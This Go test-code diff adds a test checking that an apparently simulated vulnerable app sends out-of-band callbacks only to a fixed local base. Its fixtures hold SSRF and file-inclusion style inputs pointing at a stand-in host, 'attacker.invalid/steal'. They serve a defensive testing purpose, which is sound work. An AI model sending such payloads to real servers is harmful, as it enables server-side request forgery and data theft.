@@ -4,7 +4,9 @@ import (
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strings"
+	"sync"
 	"testing"
 )
 
@@ -140,6 +142,46 @@ func TestSimulatedInjectionMarkers(t *testing.T) {
 		rec, body := doJSON(t, a, http.MethodGet, tc.target, "tok-alpha-user", nil, "")
 		if rec.Code != http.StatusOK || body[tc.key] != tc.want {
 			t.Errorf("%s: status=%d body=%v, want %s=%s", tc.target, rec.Code, body, tc.key, tc.want)
+		}
+	}
+}
+
+func TestOOBCallbackUsesFixedBaseOnly(t *testing.T) {
+	var mu sync.Mutex
+	paths := []string{}
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		mu.Lock()
+		paths = append(paths, r.URL.Path)
+		mu.Unlock()
+		w.WriteHeader(http.StatusNoContent)
+	}))
+	defer srv.Close()
+
+	a := newTestApp()
+	a.oobBase = srv.URL
+	a.oobHTTP = srv.Client()
+
+	cases := []struct {
+		target string
+		want   string
+	}{
+		{"/api/v1/fetch?url=" + url.QueryEscape("http://attacker.invalid/steal?x=aegis-oob-ssrf-token"), "/oob/aegis-oob-ssrf-token"},
+		{"/api/v1/static?file=" + url.QueryEscape("http://attacker.invalid/x?f=aegis-oob-lfi-token"), "/oob/aegis-oob-lfi-token"},
+	}
+	for _, tc := range cases {
+		rec, _ := doJSON(t, a, http.MethodGet, tc.target, "tok-alpha-user", nil, "")
+		if rec.Code != http.StatusOK {
+			t.Errorf("%s: status=%d", tc.target, rec.Code)
+		}
+	}
+	mu.Lock()
+	defer mu.Unlock()
+	if len(paths) != len(cases) {
+		t.Fatalf("callbacks = %v, want %d fixed-base paths", paths, len(cases))
+	}
+	for i, tc := range cases {
+		if paths[i] != tc.want {
+			t.Errorf("callback %d = %q, want %q", i, paths[i], tc.want)
 		}
 	}
 }
